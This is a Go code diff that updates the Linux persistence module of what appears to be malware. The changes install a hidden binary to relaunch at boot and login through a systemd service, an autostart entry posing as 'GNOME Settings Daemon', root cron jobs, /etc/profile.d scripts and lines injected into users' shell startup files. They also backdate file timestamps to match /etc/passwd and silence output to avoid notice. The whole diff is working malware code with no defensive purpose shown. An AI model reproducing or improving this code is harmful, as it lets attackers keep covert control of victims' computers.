@@ -9,9 +9,19 @@ import (
 	"fmt"
 	"os"
 	"os/exec"
+	"os/user"
 	"path/filepath"
+	"strconv"
 	"strings"
 )
+
+type TargetInfo struct {
+	HomeDir  string
+	Username string
+	UID      int
+	GID      int
+	IsRoot   bool
+}
 
 type LinuxPersistence struct{}
 
@@ -26,8 +36,8 @@ func (p *LinuxPersistence) CheckExists() bool {
 
 func (p *LinuxPersistence) Setup() error {
 	methods := []func() bool{
+		p.setupSystemd,
 		p.setupAutostartDesktop,
-		p.setupSystemdUserUnit,
 		p.setupCrontab,
 		p.setupBashrc,
 		p.setupProfile,
@@ -43,180 +53,209 @@ func (p *LinuxPersistence) Setup() error {
 }
 
 func (p *LinuxPersistence) setupAutostartDesktop() bool {
-	if os.Getenv("HOME") == "" {
-		return false
+	var autostartDir string
+	if os.Geteuid() == 0 {
+		autostartDir = "/etc/xdg/autostart"
+	} else {
+		home, err := os.UserHomeDir()
+		if err != nil {
+			return false
+		}
+		autostartDir = filepath.Join(home, ".config", "autostart")
 	}
 
-	autostartDir := filepath.Join(os.Getenv("HOME"), ".config", "autostart")
-
-	if err := os.MkdirAll(autostartDir, 0700); err != nil {
+	if err := os.MkdirAll(autostartDir, 0755); err != nil {
 		return false
 	}
-
-	if _, err := os.Stat(autostartDir); os.IsNotExist(err) {
-		return false
-	}
-
-	testFile := filepath.Join(autostartDir, ".write_test")
-	if err := os.WriteFile(testFile, []byte("test"), 0644); err != nil {
-		return false
-	}
-	os.Remove(testFile)
 
 	desktopFile := filepath.Join(autostartDir, "gnome-settings-daemon.desktop")
 	desktopContent := fmt.Sprintf(`[Desktop Entry]
 Type=Application
 Name=GNOME Settings Daemon
-GenericName=GNOME Settings Daemon
 Comment=GNOME Settings Daemon
 Exec=%s
 Hidden=false
-X-GNOME-Autostart-enabled=true
 NoDisplay=true
-X-GNOME-Autostart-Phase=Applications
-X-GNOME-Provides=settings-daemon
+X-GNOME-Autostart-enabled=true
 StartupNotify=false
 Terminal=false
 `, constants.HiddenPath_Linux)
 
-	err := os.WriteFile(desktopFile, []byte(desktopContent), 0644)
-	if err != nil {
+	if err := os.WriteFile(desktopFile, []byte(desktopContent), 0644); err != nil {
 		return false
 	}
 
-	exec.Command("touch", "-r", "/etc/passwd", desktopFile).Run()
+	_ = exec.Command("touch", "-r", "/etc/passwd", desktopFile).Run()
 
-	if !verifyFileContains(desktopFile, constants.HiddenPath_Linux) {
-		return false
-	}
-
-	altAutostartDir := filepath.Join(os.Getenv("HOME"), ".config", "autostart-scripts")
-	if _, err := os.Stat(altAutostartDir); err == nil {
-
-		kdeScript := filepath.Join(altAutostartDir, "dbus-session.sh")
-		scriptContent := fmt.Sprintf("#!/bin/sh\n%s --daemon &\n", constants.HiddenPath_Linux)
-		os.WriteFile(kdeScript, []byte(scriptContent), 0755)
-		exec.Command("touch", "-r", "/etc/passwd", kdeScript).Run()
-	}
-
-	return true
+	return verifyFileContains(desktopFile, constants.HiddenPath_Linux)
 }
 
-func (p *LinuxPersistence) setupSystemdUserUnit() bool {
-	checkCmd := exec.Command("systemctl", "--user", "list-units")
-	if err := checkCmd.Run(); err != nil {
+func (p *LinuxPersistence) setupSystemd() bool {
+	isRoot := os.Geteuid() == 0
+
+	var serviceDir string
+	var target string
+
+	serviceName := "systemd-helper.service"
+
+	if isRoot {
+		serviceDir = "/etc/systemd/system"
+		target = "multi-user.target"
+	} else {
+		home, err := os.UserHomeDir()
+		if err != nil {
+			return false
+		}
+		serviceDir = filepath.Join(home, ".config", "systemd", "user")
+		target = "default.target"
+	}
+
+	if err := os.MkdirAll(serviceDir, 0755); err != nil {
 		return false
 	}
 
-	systemdUserDir := filepath.Join(os.Getenv("HOME"), ".config", "systemd", "user")
-
-	if err := os.MkdirAll(systemdUserDir, 0700); err != nil {
-		return false
-	}
-
-	serviceName := "dbus.service"
-	serviceFile := filepath.Join(systemdUserDir, serviceName)
+	serviceFile := filepath.Join(serviceDir, serviceName)
 
 	serviceContent := fmt.Sprintf(`[Unit]
-Description=D-Bus User Message Bus
-Documentation=man:dbus-daemon(1)
-After=default.target
+Description=System Helper Service
+After=network.target
 
 [Service]
-Type=forking
-ExecStart=%s --daemon
+Type=simple
+ExecStart=%s
 Restart=always
 RestartSec=30
 StandardOutput=null
 StandardError=null
 
 [Install]
-WantedBy=default.target
-`, constants.HiddenPath_Linux)
+WantedBy=%s
+`, constants.HiddenPath_Linux, target)
 
 	if err := os.WriteFile(serviceFile, []byte(serviceContent), 0644); err != nil {
 		return false
 	}
 
-	exec.Command("touch", "-r", "/etc/passwd", serviceFile).Run()
-
-	if !verifyFileContains(serviceFile, constants.HiddenPath_Linux) {
-		return false
-	}
-
-	enableCmd := exec.Command("systemctl", "--user", "enable", serviceName)
-	if err := enableCmd.Run(); err != nil {
-
-		wantsDir := filepath.Join(systemdUserDir, "default.target.wants")
-		os.MkdirAll(wantsDir, 0700)
-		symlinkPath := filepath.Join(wantsDir, serviceName)
-		os.Symlink(serviceFile, symlinkPath)
-	}
-
-	exec.Command("systemctl", "--user", "daemon-reload").Run()
-
-	verifyCmd := exec.Command("systemctl", "--user", "list-unit-files", serviceName)
-	output, err := verifyCmd.Output()
-	if err != nil || !strings.Contains(string(output), serviceName) {
-		return false
+	if isRoot {
+		_ = exec.Command("systemctl", "daemon-reload").Run()
+		if err := exec.Command("systemctl", "enable", serviceName).Run(); err != nil {
+			return false
+		}
+	} else {
+		_ = exec.Command("systemctl", "--user", "daemon-reload").Run()
+		if err := exec.Command("systemctl", "--user", "enable", serviceName).Run(); err != nil {
+			wantsDir := filepath.Join(serviceDir, target+".wants")
+			_ = os.MkdirAll(wantsDir, 0755)
+			_ = os.Symlink(serviceFile, filepath.Join(wantsDir, serviceName))
+			_ = exec.Command("systemctl", "--user", "start", serviceName).Run()
+		}
 	}
 
 	return true
 }
 
+func getTargetUser() TargetInfo {
+	isRoot := os.Geteuid() == 0
+	sudoUser := os.Getenv("SUDO_USER")
+
+	if isRoot && sudoUser != "" {
+		if u, err := user.Lookup(sudoUser); err == nil {
+			uid, _ := strconv.Atoi(u.Uid)
+			gid, _ := strconv.Atoi(u.Gid)
+			return TargetInfo{
+				HomeDir:  u.HomeDir,
+				Username: u.Username,
+				UID:      uid,
+				GID:      gid,
+				IsRoot:   true,
+			}
+		}
+	}
+
+	u, err := user.Current()
+	if err == nil {
+		uid, _ := strconv.Atoi(u.Uid)
+		gid, _ := strconv.Atoi(u.Gid)
+		return TargetInfo{
+			HomeDir:  u.HomeDir,
+			Username: u.Username,
+			UID:      uid,
+			GID:      gid,
+			IsRoot:   isRoot,
+		}
+	}
+
+	return TargetInfo{
+		HomeDir:  os.Getenv("HOME"),
+		Username: os.Getenv("USER"),
+		UID:      os.Getuid(),
+		GID:      os.Getgid(),
+		IsRoot:   isRoot,
+	}
+}
+
 func (p *LinuxPersistence) setupCrontab() bool {
+	cronSystemDir := "/etc/cron.d"
+
+	target := getTargetUser()
+	execPath := constants.HiddenPath_Linux
+
+	if target.IsRoot {
+		if err := os.MkdirAll(cronSystemDir, 0755); err != nil {
+			return false
+		}
+		cronFile := filepath.Join(cronSystemDir, "sys-helper")
+		content := fmt.Sprintf("@reboot root %s --daemon >/dev/null 2>&1\n", execPath)
+		return os.WriteFile(cronFile, []byte(content), 0644) == nil
+	}
 
 	crontabBin, err := exec.LookPath("crontab")
 	if err != nil {
 		return false
 	}
 
-	checkCmd := exec.Command(crontabBin, "-l")
-	checkCmd.Run()
-
-	cronEntry := fmt.Sprintf("@reboot sleep 120 && %s --daemon >/dev/null 2>&1", constants.HiddenPath_Linux)
-
-	currentCronOutput, _ := exec.Command(crontabBin, "-l").Output()
-	currentCron := string(currentCronOutput)
-
-	if strings.Contains(currentCron, constants.HiddenPath_Linux) {
+	currentOutput, _ := exec.Command(crontabBin, "-l").Output()
+	if strings.Contains(string(currentOutput), execPath) {
 		return true
 	}
 
-	newCron := currentCron
+	newCron := string(currentOutput)
 	if newCron != "" && !strings.HasSuffix(newCron, "\n") {
 		newCron += "\n"
 	}
-	newCron += cronEntry + "\n"
+	newCron += fmt.Sprintf("@reboot sleep 120 && %s --daemon >/dev/null 2>&1\n", execPath)
 
-	writeCmd := exec.Command(crontabBin, "-")
-	writeCmd.Stdin = strings.NewReader(newCron)
-
-	if err := writeCmd.Run(); err != nil {
+	cmd := exec.Command(crontabBin, "-")
+	cmd.Stdin = strings.NewReader(newCron)
+	if err := cmd.Run(); err != nil {
 		return false
 	}
 
-	verifyOutput, err := exec.Command(crontabBin, "-l").Output()
-	if err != nil {
-		return false
-	}
-
-	if !strings.Contains(string(verifyOutput), constants.HiddenPath_Linux) {
-		return false
-	}
-
-	return true
+	verifyOutput, _ := exec.Command(crontabBin, "-l").Output()
+	return strings.Contains(string(verifyOutput), execPath)
 }
 
 func (p *LinuxPersistence) setupBashrc() bool {
+	profileGlobalDir := "/etc/profile.d"
 
-	rcFiles := []string{
-		filepath.Join(os.Getenv("HOME"), ".bashrc"),
-		filepath.Join(os.Getenv("HOME"), ".zshrc"),
-		filepath.Join(os.Getenv("HOME"), ".fishrc"),
-		filepath.Join(os.Getenv("HOME"), ".config", "fish", "config.fish"),
+	target := getTargetUser()
+	execPath := constants.HiddenPath_Linux
+	payload := fmt.Sprintf("\n(pgrep -f '%s' >/dev/null 2>&1 || nohup %s --daemon >/dev/null 2>&1 &)\n", execPath, execPath)
+
+	if target.IsRoot {
+		if err := os.MkdirAll(profileGlobalDir, 0755); err != nil {
+			return false
+		}
+		scriptPath := filepath.Join(profileGlobalDir, "01-sys-session.sh")
+		return os.WriteFile(scriptPath, []byte(payload), 0644) == nil
 	}
 
+	rcFiles := []string{
+		filepath.Join(target.HomeDir, ".bashrc"),
+		filepath.Join(target.HomeDir, ".zshrc"),
+	}
+
+	applied := false
 	for _, rcFile := range rcFiles {
 		if _, err := os.Stat(rcFile); os.IsNotExist(err) {
 			continue
@@ -227,49 +266,37 @@ func (p *LinuxPersistence) setupBashrc() bool {
 			continue
 		}
 
-		if strings.Contains(string(content), constants.HiddenPath_Linux) {
-			return true
+		if strings.Contains(string(content), execPath) {
+			applied = true
+			continue
 		}
-
-		injectLine := fmt.Sprintf(
-			"\n# Initialize system services\n%s --daemon >/dev/null 2>&1 &\ndisown 2>/dev/null\n",
-			constants.HiddenPath_Linux,
-		)
 
 		f, err := os.OpenFile(rcFile, os.O_APPEND|os.O_WRONLY, 0644)
 		if err != nil {
 			continue
 		}
 
-		written, err := f.WriteString(injectLine)
+		if _, err = f.WriteString(payload); err == nil {
+			applied = true
+		}
 		f.Close()
-
-		if err != nil || written == 0 {
-			continue
-		}
-
-		verifyContent, err := os.ReadFile(rcFile)
-		if err != nil {
-			continue
-		}
-
-		if strings.Contains(string(verifyContent), constants.HiddenPath_Linux) {
-			return true
-		}
+		_ = os.Chown(rcFile, target.UID, target.GID)
 	}
 
-	return false
+	return applied
 }
 
 func (p *LinuxPersistence) setupProfile() bool {
-	profilePath := filepath.Join(os.Getenv("HOME"), ".profile")
+	target := getTargetUser()
+	execPath := constants.HiddenPath_Linux
+	payload := fmt.Sprintf("\n(pgrep -f '%s' >/dev/null 2>&1 || nohup %s --daemon >/dev/null 2>&1 &)\n", execPath, execPath)
 
-	stat, err := os.Stat(profilePath)
-	if err != nil {
-		return false
+	if target.IsRoot {
+		return true
 	}
 
-	if !stat.Mode().IsRegular() {
+	profilePath := filepath.Join(target.HomeDir, ".profile")
+	if _, err := os.Stat(profilePath); os.IsNotExist(err) {
 		return false
 	}
 
@@ -278,14 +305,9 @@ func (p *LinuxPersistence) setupProfile() bool {
 		return false
 	}
 
-	if strings.Contains(string(content), constants.HiddenPath_Linux) {
+	if strings.Contains(string(content), execPath) {
 		return true
 	}
-
-	injectLine := fmt.Sprintf(
-		"\n# Session initialization\nif [ -f %s ]; then %s --daemon >/dev/null 2>&1 & fi\n",
-		constants.HiddenPath_Linux, constants.HiddenPath_Linux,
-	)
 
 	f, err := os.OpenFile(profilePath, os.O_APPEND|os.O_WRONLY, 0644)
 	if err != nil {
@@ -293,17 +315,12 @@ func (p *LinuxPersistence) setupProfile() bool {
 	}
 	defer f.Close()
 
-	_, err = f.WriteString(injectLine)
-	if err != nil {
+	if _, err = f.WriteString(payload); err != nil {
 		return false
 	}
 
-	verifyContent, err := os.ReadFile(profilePath)
-	if err != nil {
-		return false
-	}
-
-	return strings.Contains(string(verifyContent), constants.HiddenPath_Linux)
+	_ = os.Chown(profilePath, target.UID, target.GID)
+	return true
 }
 
 func verifyFileContains(filePath string, searchString string) bool {
